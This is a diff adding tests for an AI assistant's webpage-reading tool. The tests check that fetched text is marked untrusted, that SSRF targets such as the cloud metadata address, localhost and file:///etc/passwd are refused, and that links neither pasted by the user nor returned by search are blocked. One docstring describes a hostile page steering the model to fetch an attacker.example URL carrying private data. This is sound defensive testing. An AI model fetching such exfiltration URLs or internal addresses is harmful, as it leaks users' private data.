@@ -180,6 +180,7 @@ async def test_a_page_can_be_read_and_comes_back_marked_as_untrusted_text(regist
     with_web(registry)
     html = b"<html><title>Guide</title><body><h1>Jollof</h1><p>" + b"Cook it slowly. " * 20 + b"</p></body></html>"
     setup(services, fetcher=fake_fetcher({("example.com", "/g"): RawResponse(200, {"content-type": "text/html"}, html)}))
+    services.web.allow_urls(owner.id, ["https://example.com/g"])   # a link the person pasted or a search returned
     r = await gateway.invoke(owner, "read_webpage", {"url": "https://example.com/g", "max_chars": 800}, channel="voice")
     assert r.status == "ok" and r.data["title"] == "Guide" and "Cook it slowly." in r.data["text"] and "untrusted" in r.data["note"]
 
@@ -190,9 +191,44 @@ async def test_internal_addresses_are_refused_through_the_tool_and_never_contact
     setup(services, fetcher=fake_fetcher(calls=calls, dns={"sneaky.example": ["10.0.0.5"]}))
     for url in ("http://169.254.169.254/latest/meta-data/", "http://localhost:9000/", "http://speaker:9000/health",
                 "https://sneaky.example/admin", "file:///etc/passwd"):
+        services.web.allow_urls(owner.id, [url])   # allowed by the link rule, so it is the address rules that must refuse it
         r = await gateway.invoke(owner, "read_webpage", {"url": url}, channel="text")
         assert "error" in r.data, url
     assert calls == []
+
+
+async def test_read_webpage_refuses_a_link_nobody_gave_it_and_never_contacts_it(registry, services, gateway, owner):
+    """The exfiltration route: a hostile page makes the model fetch https://attacker/?d=<private data>."""
+    with_web(registry)
+    calls = []
+    setup(services, fetcher=fake_fetcher(calls=calls))
+    r = await gateway.invoke(owner, "read_webpage", {"url": "https://attacker.example/?d=what+eden+knows"}, channel="text")
+    assert "pasted" in r.data["error"] and calls == []
+
+
+async def test_search_result_links_open_but_a_changed_link_does_not(registry, services, gateway, owner):
+    with_web(registry)
+    calls = []
+    html = b"<html><title>Jollof</title><body><p>" + b"Cook it slowly. " * 20 + b"</p></body></html>"
+    setup(services, fetcher=fake_fetcher({("example.com", "/j"): RawResponse(200, {"content-type": "text/html"}, html)}, calls=calls))
+    await gateway.invoke(owner, "web_search", {"query": "jollof"}, channel="text")           # returns https://example.com/j
+    ok = await gateway.invoke(owner, "read_webpage", {"url": "https://example.com/j#top"}, channel="text")
+    assert ok.status == "ok" and ok.data["title"] == "Jollof" and calls == [("example.com", "/j")]
+    leak = await gateway.invoke(owner, "read_webpage", {"url": "https://example.com/j?leak=secret"}, channel="text")
+    assert "pasted" in leak.data["error"] and len(calls) == 1
+    other = await gateway.invoke(services.users.create_user("bola", "Bola", "family", "correct horse battery"),
+                                 "read_webpage", {"url": "https://example.com/j"}, channel="text")
+    assert "pasted" in other.data["error"]                                                    # another person's links do not carry over
+
+
+async def test_a_link_the_person_types_in_the_chat_can_be_read(registry, services, gateway, owner):
+    with_web(registry)
+    calls = []
+    html = b"<html><title>Mine</title><body><p>" + b"Hello there. " * 30 + b"</p></body></html>"
+    setup(services, fetcher=fake_fetcher({("example.com", "/p"): RawResponse(200, {"content-type": "text/html"}, html)}, calls=calls))
+    g = FakeProvider("gemini", [call("gemini", "read_webpage", {"url": "https://example.com/p"}), text("gemini", "done")])
+    out = await ChatAgent(services, registry, gateway, LLMRouter([g])).handle(owner, "please read https://example.com/p.")
+    assert out["tools_used"] == ["read_webpage"] and calls == [("example.com", "/p")]
 
 
 async def test_page_reading_can_be_switched_off(registry, services, gateway, owner):
